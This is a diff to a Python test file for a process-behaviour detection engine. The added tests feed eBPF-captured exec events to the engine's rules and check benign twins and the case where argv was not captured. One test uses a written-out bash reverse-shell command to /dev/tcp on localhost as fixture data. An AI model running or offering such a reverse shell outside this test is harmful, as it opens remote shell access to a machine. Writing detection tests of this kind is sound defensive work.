@@ -250,6 +250,68 @@ def test_explicit_command_matches_with_exact_evidence_and_priority(
     assert BEHAVIOR_DIMENSIONS[rule_id] == dimension
 
 
+def exec_observation(argv: list[str], executable: str | None = None) -> Event:
+    """process.exec_observed carrying argv captured in-kernel at exec (eBPF path)."""
+    return Event(
+        id=uuid4(),
+        device_id=uuid4(),
+        schema_version=1,
+        timestamp=datetime.now(UTC),
+        event_type="process.exec_observed",
+        source="process_ebpf",
+        severity_hint="normal",
+        metadata_={},
+        data={
+            "pid": 731,
+            "ppid": 1,
+            "name": argv[0].rsplit("/", 1)[-1],
+            "executable": executable or f"/usr/bin/{argv[0]}",
+            "uid": 1000,
+            "command_line": argv,
+            "executed_at": "2026-11-22T03:00:00+00:00",
+            "boot_id": "11111111-2222-3333-4444-555555555555",
+            "process_start_time_ns": 1000,
+            "kernel_event_time_ns": 2000,
+        },
+    )
+
+
+@pytest.mark.parametrize("rule_id,argv,benign,score,severity,dimension", CASES)
+def test_kernel_argv_from_exec_event_matches_the_same_rules(
+    rule_id: str,
+    argv: list[str],
+    benign: list[str],
+    score: int,
+    severity: str,
+    dimension: str,
+) -> None:
+    event = exec_observation(argv)
+    result = next((r for r in engine().evaluate(event) if r.rule_id == rule_id), None)
+    assert result is not None
+    assert (result.score_contribution, result.severity) == (score, severity)
+    assert "in-kernel argv" in result.reason and "not proof" in result.reason.lower()
+
+
+@pytest.mark.parametrize("rule_id,argv,benign,score,severity,dimension", CASES)
+def test_kernel_argv_benign_twin_does_not_match(
+    rule_id: str,
+    argv: list[str],
+    benign: list[str],
+    score: int,
+    severity: str,
+    dimension: str,
+) -> None:
+    assert rule_id not in {r.rule_id for r in engine().evaluate(exec_observation(benign))}
+
+
+def test_exec_event_without_kernel_argv_is_not_evidence() -> None:
+    # The capture-miss case: an exec whose argv could not be read carries no
+    # command_line, so it must raise nothing (absence is never evidence).
+    event = exec_observation(["bash", "-c", "bash -i >& /dev/tcp/127.0.0.1/4444 0>&1"])
+    event.data["command_line"] = []
+    assert engine().evaluate(event) == []
+
+
 @pytest.mark.parametrize("rule_id,argv,benign,score,severity,dimension", CASES)
 def test_nearby_benign_command_does_not_match(
     rule_id: str,
